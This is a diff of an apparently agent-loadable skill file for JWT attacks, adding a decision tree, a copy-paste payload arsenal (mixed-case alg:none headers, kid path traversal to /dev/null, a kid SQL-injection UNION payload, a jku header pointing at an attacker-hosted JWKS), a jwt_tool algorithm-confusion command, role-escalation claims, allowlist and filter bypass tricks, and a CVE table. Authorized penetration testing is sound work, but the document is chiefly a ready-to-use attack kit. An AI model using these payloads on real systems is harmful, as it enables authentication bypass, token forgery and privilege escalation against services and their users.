@@ -1,7 +1,7 @@
 ---
 name: godmode-jwt
 description: "JSON Web Token attacks for authorized web/API/mobile testing: forge and tamper with JWTs via alg:none, RS256->HS256 algorithm confusion (public key as HMAC secret), weak HMAC-secret cracking (hashcat/jwt_tool), kid header injection (path traversal, SQLi, command), jku/x5u header SSRF to attacker JWKS, JWKS spoofing, claim tampering (sub/role/admin), expiry and replay, and ES256 psychic-signature (CVE-2022-21449) issues. Covers token discovery, header/claim decoding, key sourcing, jwt_tool automation and Burp JWT Editor. Load when a session, bearer, access, id, or refresh token is a JWT (eyJ...), or when triaging a suspected JWT auth flaw."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: auth
 surface: "Web / API / mobile token-based authentication"
@@ -78,6 +78,17 @@ sources:
     url: "https://www.rfc-editor.org/rfc/rfc8725.html"
     date: "2020-02"
     kind: standard
+  - title: "Intigriti — Exploiting JWT vulnerabilities: a complete guide"
+    url: "https://www.intigriti.com/researchers/blog/hacking-tools/exploiting-jwt-vulnerabilities"
+    date: "2024"
+    kind: research
+  - title: "INCIBE-CERT — CVE-2026-44699 (LibJWT zero-length HMAC key via alg-less JWK)"
+    url: "https://www.incibe.es/en/incibe-cert/early-warning/vulnerabilities/cve-2026-44699"
+    date: "2026"
+    kind: cve
+  - title: "Tenable WAS — JWT signature bypass via kid SQL injection (plugin 115299)"
+    url: "https://www.tenable.com/plugins/was/115299"
+    kind: advisory
 ---
 
 # JWT Attacks — Offensive Testing Methodology
@@ -139,12 +150,34 @@ Three cheap probes decide almost everything. Keep your own valid token as the ba
 #   Accepted -> forge anything with no key.
 
 # PROBE 3 — Which algorithm is actually enforced?
-#   RS256 token + JWKS present -> try algorithm confusion.
+#   RS256/ES256 token + JWKS present -> try algorithm confusion.
 #   HS256 token -> try weak-secret crack.
 #   ES256/ES384/ES512 -> test for the psychic-signature / null-signature class.
+
+# PROBE 4 — Header key-source surface
+#   kid present?  -> path-traversal/SQLi/command sinks (Section 4).
+#   jku/x5u present or accepted? -> SSRF to attacker JWKS (Section 5).
+#   jwk/x5c honored? -> self-signed key injection (Section 6).
+
+# PROBE 5 — Parser / claim differential
+#   Duplicate a claim ({"role":"user","role":"admin"}); if privilege flips, signer and app
+#   read different occurrences (last-key-wins). See bypasses.md §5.
 ```
 
-Decision tree: Probe 1 accepted -> stop, you win. Else Probe 2. Else branch on `alg` into the Exploitation sections below.
+Decision tree (choose the cheapest path that the baseline allows):
+
+```text
+Probe 1 accepted (tamper + keep sig)         -> verification off. Forge freely. CRITICAL. STOP.
+else Probe 2 accepted (alg:none family)      -> forge with no key. STOP.
+else alg == HS*                              -> crack secret OFFLINE (Section 3). zero target noise.
+else alg == RS*/ES* AND public key obtainable-> algorithm confusion RS->HS (Section 2).
+     | no JWKS exposed                        -> recover public key from 2 tokens (rsa_sign2n).
+else kid present                             -> kid injection: /dev/null empty-key > SQLi > path (Section 4).
+else jku/x5u honored                         -> host attacker JWKS, SSRF the fetch (Section 5).
+else jwk/x5c honored                         -> embed self-signed key (Section 6).
+else alg == ES* on a Java 15-18 backend      -> psychic signature (r=0,s=0) (Section 7).
+else                                          -> claim/parser differential + replay (bypasses.md).
+```
 
 ---
 
@@ -262,25 +295,56 @@ Once you control the signature, change what matters: `role`/`is_admin`/`scope`/`
 
 ---
 
+## Payload Arsenal
+
+The curated set below covers the common path; the **full copy-paste arsenal** — every `alg:none` variant, RS/ES->HS confusion recipe, `kid` traversal/SQLi/command sinks, `jku`/`x5u` allowlist bypasses, `jwk`/`x5c` injection, crypto-bug payloads, claim-tampering target list, and the complete jwt_tool/hashcat recipe sheet — is in [`arsenal.md`](arsenal.md). Load it when you need the exhaustive variants for a specific header/verifier.
+
+```text
+# alg:none family (empty signature, keep trailing dot)
+{"alg":"none"} {"alg":"None"} {"alg":"NONE"} {"alg":"nOnE"}    header.payload.
+# kid -> empty HMAC key (sign HS256 with "")
+{"alg":"HS256","kid":"../../../../../../dev/null"}
+# kid SQLi -> known key
+{"alg":"HS256","kid":"x' UNION SELECT 'attackerkey'-- -"}
+# jku SSRF to attacker JWKS (sign with your private key)
+{"alg":"RS256","kid":"atk","jku":"https://oast/jwks.json"}
+# RS256->HS256 confusion (sign HS256 with the RSA PUBLIC key bytes)
+python3 jwt_tool.py "$JWT" -X k -pk public.pem
+# ES* psychic signature (Java 15-18): r=0,s=0 zeroed signature
+# claim escalation
+"role":"admin"  "is_admin":true  "scope":"admin"  "sub":"<victim-id>"
+```
+
+## Bypass Playbook
+
+JWT bugs are verification-logic flaws, not WAF-payload problems — the "bypass" makes the verify path do the wrong thing. High-signal moves (full set, each tied to the defense it defeats, in [`bypasses.md`](bypasses.md)):
+
+- **`alg:none` filters:** mixed case (`None`/`NONE`/`nOnE`), key reorder/whitespace, strip `alg` / `{"alg":null}` for dispatch type-confusion, non-empty garbage sig under `none`.
+- **Confusion acceptance:** if HS256 is rejected, try HS384/HS512; match exact public-key bytes (PEM±trailing `\n`, DER, PKCS#1 vs PKCS#8).
+- **`jku`/`x5u` host allowlist:** userinfo `@`, fragment `#`, suffix `trusted.oast`, encoded `%2f..%2f`, or chain an in-scope open redirect on the trusted host.
+- **`kid` sanitizers:** `....//` nested traversal, URL/double-URL encoding, SQLi-WAF evasion on the key-lookup query.
+- **Parser/claim differential:** duplicate claims (last-key-wins), type juggling (`"admin":1`), Unicode/case in role checks.
+- **Replay:** remove `exp`, stack clock-skew leeway, or race a single-use `jti` with parallel requests.
+
+Cross-surface WAF evasion lives in `godmode-waf-bypass`; SSRF egress tricks for the `jku` fetch in `godmode-ssrf`.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify every CVE number and affected version against the vendor advisory before reporting — do not cite from memory.
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
+| 2026 | **CVE-2026-44699 (LibJWT)** — a JWK with no `alg` lets the verifier pick the algorithm from the token header; HMAC then runs with a **zero-length key**, so forging needs no secret | apps using vulnerable LibJWT | INCIBE-CERT — verify version range; a modern "empty-key" confusion |
+| 2026 | **Algorithm-confusion CVEs keep landing** — e.g. Hono JWT middleware and Parse Server OAuth adapters (reported CVSS ~9.3) | framework JWT middleware / SSO adapters | verify exact CVE IDs + affected versions against the vendor advisory before citing |
+| 2025 | **python-jose `alg:none` acceptance** (reported CVE-2025-61152) | apps using affected python-jose | verify against advisory; classic none-acceptance regression |
 | 2022-04 | **CVE-2022-21449 "Psychic Signatures"** — ECDSA `(0,0)` accepted as valid | Java 15–18 verifying ES256/384/512 JWTs | Blank signature forges any ES* token — NVD |
 | 2023-08 | **Three New Attacks on JWT** — polyglot tokens, `jku`/JWKS confusion, sign/encrypt mix-ups in JOSE libs | JOSE/JWE-capable stacks | Tervoort, Black Hat USA 2023 whitepaper |
 | 2024 | **CVE-2024-54150 (cjwt)** — algorithm-confusion token forgery, fixed 2.3.0 | apps embedding cjwt | PentesterLab write-up; verify version range |
+| ongoing | **`kid` SQL injection -> signature bypass** — kid value reaches a key-lookup query; UNION a known key, sign with it | apps using `kid` as a DB key selector | Tenable WAS plugin 115299 documents the pattern |
 | ongoing | **Mixed-case `none`** (`None`/`NONE`/`nOnE`) past naive filters | libs blocking only lowercase | RFC 8725 explicitly warns |
 | ongoing | **RS256->HS256 confusion** where one verify function accepts multiple alg families with the same key store | any dual-algorithm verifier | the single most reliable JWT forgery in the wild |
-
----
-
-## WAF / Filter / Defense Bypass
-
-- Case-mutate `alg:none`.
-- For `jku`/`x5u` host allowlists: userinfo (`@`), fragment, and suffix-match tricks (above); chain an in-scope open redirect/SSRF so the fetched URL is "trusted."
-- For algorithm confusion, if the server rejects HS256 outright, try other HMAC families (HS384/HS512) and verify the exact key byte encoding (PEM with/without trailing newline, DER).
 
 ---
 
@@ -342,5 +406,9 @@ python3 jwt_tool.py "$JWT" -X i                          # jwk header injection
 - Tervoort, "Three New Attacks Against JSON Web Tokens," Black Hat USA 2023 — https://i.blackhat.com/BH-US-23/Presentations/US-23-Tervoort-Three-New-Attacks-Against-JSON-Web-Tokens-whitepaper.pdf
 - NVD — CVE-2022-21449 — https://nvd.nist.gov/vuln/detail/CVE-2022-21449
 - PentesterLab — CVE-2024-54150 algorithm confusion — https://pentesterlab.com/blog/another-jwt-algorithm-confusion-cve-2024-54150
+- INCIBE-CERT — CVE-2026-44699 (LibJWT zero-length HMAC key) — https://www.incibe.es/en/incibe-cert/early-warning/vulnerabilities/cve-2026-44699
+- Tenable WAS — JWT signature bypass via kid SQLi (plugin 115299) — https://www.tenable.com/plugins/was/115299
+- Intigriti — Exploiting JWT vulnerabilities: a complete guide — https://www.intigriti.com/researchers/blog/hacking-tools/exploiting-jwt-vulnerabilities
 - RFC 8725 — JWT Best Current Practices — https://www.rfc-editor.org/rfc/rfc8725.html
 - HackTricks — JWT attacks — https://book.hacktricks.xyz/pentesting-web/hacking-jwt-json-web-tokens
+- Companion files: [`arsenal.md`](arsenal.md) (full payload set), [`bypasses.md`](bypasses.md) (verifier/filter bypasses).
